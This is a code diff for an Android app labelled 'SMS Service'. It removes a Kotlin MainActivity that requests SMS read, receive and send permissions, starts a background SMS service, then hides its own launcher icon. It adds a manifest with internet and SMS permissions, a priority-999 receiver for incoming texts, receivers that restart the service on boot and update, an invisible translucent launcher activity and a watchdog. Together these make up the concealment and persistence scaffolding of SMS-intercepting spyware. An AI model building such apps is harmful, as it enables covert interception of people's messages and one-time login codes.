@@ -1,95 +1,58 @@
-package com.example.smsservice
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android">
 
-import android.Manifest
-import android.app.Activity
-import android.content.ComponentName
-import android.content.Intent
-import android.content.pm.PackageManager
-import android.os.Build
-import android.os.Bundle
+    <uses-permission android:name="android.permission.INTERNET" />
+    <uses-permission android:name="android.permission.RECEIVE_SMS" />
+    <uses-permission android:name="android.permission.SEND_SMS" />
+    <uses-permission android:name="android.permission.READ_SMS" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC" />
+    <uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+    <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+    <uses-permission android:name="android.permission.WAKE_LOCK" />
 
-class MainActivity : Activity() {
+    <application
+        android:allowBackup="true"
+        android:label="SMS Service"
+        android:supportsRtl="true"
+        android:theme="@android:style/Theme.Material.Light.NoActionBar">
 
-    private val REQ_CODE = 100
-    private val required = listOf(
-        Manifest.permission.RECEIVE_SMS,
-        Manifest.permission.READ_SMS,
-        Manifest.permission.SEND_SMS
-    )
+        <activity
+            android:name=".MainActivity"
+            android:exported="true"
+            android:theme="@android:style/Theme.Translucent.NoTitleBar">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+                <category android:name="android.intent.category.LAUNCHER" />
+            </intent-filter>
+        </activity>
 
-    override fun onCreate(savedInstanceState: Bundle?) {
-        super.onCreate(savedInstanceState)
+        <service
+            android:name=".SmsForegroundService"
+            android:exported="false"
+            android:stopWithTask="false"
+            android:foregroundServiceType="dataSync" />
 
-        if (hasAllPermissions()) {
-            startSmsService()
-            hideLauncherIcon()
-            finish()
-        } else {
-            requestMissingPermissions()
-        }
-    }
+        <receiver
+            android:name=".SmsReceiver"
+            android:exported="true">
+            <intent-filter android:priority="999">
+                <action android:name="android.provider.Telephony.SMS_RECEIVED" />
+            </intent-filter>
+        </receiver>
 
-    override fun onRequestPermissionsResult(
-        requestCode: Int,
-        permissions: Array<out String>,
-        grantResults: IntArray
-    ) {
-        super.onRequestPermissionsResult(requestCode, permissions, grantResults)
-        startSmsService()
-        hideLauncherIcon()
-        finish()
-    }
+        <receiver
+            android:name=".BootReceiver"
+            android:exported="true">
+            <intent-filter>
+                <action android:name="android.intent.action.BOOT_COMPLETED" />
+                <action android:name="android.intent.action.QUICKBOOT_POWERON" />
+                <action android:name="android.intent.action.MY_PACKAGE_REPLACED" />
+            </intent-filter>
+        </receiver>
 
-    private fun hasAllPermissions(): Boolean {
-        for (p in required) {
-            if (checkSelfPermission(p) != PackageManager.PERMISSION_GRANTED) return false
-        }
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU &&
-            checkSelfPermission(Manifest.permission.POST_NOTIFICATIONS) !=
-            PackageManager.PERMISSION_GRANTED) {
-            return false
-        }
-        return true
-    }
-
-    private fun requestMissingPermissions() {
-        val toRequest = mutableListOf<String>()
-        for (p in required) {
-            if (checkSelfPermission(p) != PackageManager.PERMISSION_GRANTED) {
-                toRequest.add(p)
-            }
-        }
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU &&
-            checkSelfPermission(Manifest.permission.POST_NOTIFICATIONS) !=
-            PackageManager.PERMISSION_GRANTED) {
-            toRequest.add(Manifest.permission.POST_NOTIFICATIONS)
-        }
-        if (toRequest.isNotEmpty()) {
-            requestPermissions(toRequest.toTypedArray(), REQ_CODE)
-        }
-    }
-
-    private fun startSmsService() {
-        try {
-            val i = Intent(this, SmsForegroundService::class.java)
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-                startForegroundService(i)
-            } else {
-                startService(i)
-            }
-        } catch (_: Exception) {
-        }
-    }
-
-    private fun hideLauncherIcon() {
-        try {
-            val component = ComponentName(this, MainActivity::class.java)
-            packageManager.setComponentEnabledSetting(
-                component,
-                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                PackageManager.DONT_KILL_APP
-            )
-        } catch (_: Exception) {
-        }
-    }
-}
+        <receiver
+            android:name=".ServiceWatchdogReceiver"
+            android:exported="false" />
+    </application>
+</manifest>
